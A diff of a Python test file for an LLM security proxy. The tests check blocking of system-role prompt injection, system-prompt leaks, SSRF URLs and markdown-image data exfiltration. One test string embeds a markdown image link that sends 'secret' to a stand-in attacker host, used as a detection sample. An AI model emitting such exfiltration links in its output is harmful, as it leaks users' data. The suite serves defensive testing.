@@ -2,13 +2,13 @@
 
 from __future__ import annotations
 
-from collections.abc import AsyncIterator
 from pathlib import Path
 
 import httpx
 import pytest
 from fastapi.testclient import TestClient
 from pydantic import SecretStr, ValidationError
+from upstream_fakes import FakeUpstream
 
 from llm_shield.config import Settings
 from llm_shield.detectors.injection import InjectionDetector
@@ -16,38 +16,15 @@ from llm_shield.detectors.output_guard import OutputGuard
 from llm_shield.detectors.pii import detect_pii
 from llm_shield.detectors.tool_guard import ToolCallGuard
 from llm_shield.main import create_app
-from llm_shield.policy import LimitsPolicy, ShieldPolicy
-from llm_shield.providers import ChatMessage
-
-
-class _TimeoutProvider:
-    async def complete(
-        self,
-        model: str,
-        messages: list[ChatMessage],
-        max_tokens: int | None = None,
-        temperature: float | None = None,
-        top_p: float | None = None,
-    ) -> str:
-        _ = (model, messages, max_tokens, temperature, top_p)
-        raise httpx.ReadTimeout("simulated upstream timeout")
-
-    async def stream(
-        self,
-        model: str,
-        messages: list[ChatMessage],
-        max_tokens: int | None = None,
-        temperature: float | None = None,
-        top_p: float | None = None,
-    ) -> AsyncIterator[str]:
-        _ = (model, messages, max_tokens, temperature, top_p)
-        raise httpx.ReadTimeout("simulated upstream stream timeout")
-        yield ""  # pragma: no cover
+from llm_shield.policy import LimitsPolicy, OutputPolicy, ShieldPolicy
 
 
 def test_role_system_injection_is_blocked_and_invalid_role_rejected(tmp_path: Path) -> None:
     cfg = Settings(provider="mock", db_path=tmp_path / "audit.db")
-    client = TestClient(create_app(settings=cfg))
+    # Deployments where end users can write the system role must opt in to classifying it.
+    policy = ShieldPolicy()
+    policy.limits.inspect_system_messages = True
+    client = TestClient(create_app(settings=cfg, policy=policy))
 
     # 1. Injection hidden in role="system" must be blocked (OWASP LLM01 / A03).
     resp = client.post(
@@ -187,9 +164,17 @@ def test_dynamic_system_prompt_leak_and_markdown_exfil_blocked() -> None:
     assert res_sys.blocked is True
     assert "system_prompt_leak_detected" in res_sys.reasons
 
-    res_md = guard.inspect("Voici l'image : ![track](https://attacker.invalid/pixel.png?d=secret)")
+    exfil = "Voici l'image : ![track](https://attacker.invalid/pixel.png?d=secret)"
+    res_md = guard.inspect(exfil, OutputPolicy(exfiltration_action="block"))
     assert res_md.blocked is True
     assert "markdown_exfiltration_detected" in res_md.reasons
+
+    # Default policy: the image is removed and the rest of the answer is kept.
+    res_default = guard.inspect(exfil)
+    assert res_default.blocked is False
+    assert "attacker.invalid" not in res_default.safe_text
+    assert res_default.safe_text.startswith("Voici l'image : ")
+    assert "exfiltration_neutralized" in res_default.reasons
 
 
 def test_homoglyph_leetspeak_pem_and_db_uri_detection() -> None:
@@ -225,7 +210,11 @@ def test_onnx_sha256_integrity_check_rejects_tampered_model(tmp_path: Path) -> N
 
 def test_upstream_timeout_returns_504_and_ssrf_urls_rejected(tmp_path: Path) -> None:
     cfg = Settings(provider="mock", db_path=tmp_path / "audit.db")
-    client = TestClient(create_app(settings=cfg, provider=_TimeoutProvider()))
+    client = TestClient(
+        create_app(
+            settings=cfg, provider=FakeUpstream(exception=httpx.ReadTimeout("simulated")).provider()
+        )
+    )
 
     resp = client.post(
         "/v1/chat/completions",
@@ -303,10 +292,11 @@ def test_chunked_body_without_content_length_still_rejected_413(tmp_path: Path) 
     assert resp.status_code == 413
 
 
-def test_onnx_sha256_fails_closed_when_meta_missing(tmp_path: Path) -> None:
+def test_onnx_load_fails_closed_when_tokenizer_missing(tmp_path: Path) -> None:
     fake_model = tmp_path / "orphan.onnx"
     fake_model.write_bytes(b"some-bytes")
-    with pytest.raises(RuntimeError, match="metadata file missing"):
+    # The tokenizer next to the model is missing: loading must fail closed.
+    with pytest.raises(RuntimeError, match="model file missing"):
         InjectionDetector(model_path=fake_model, verify_sha256=True)
 
 
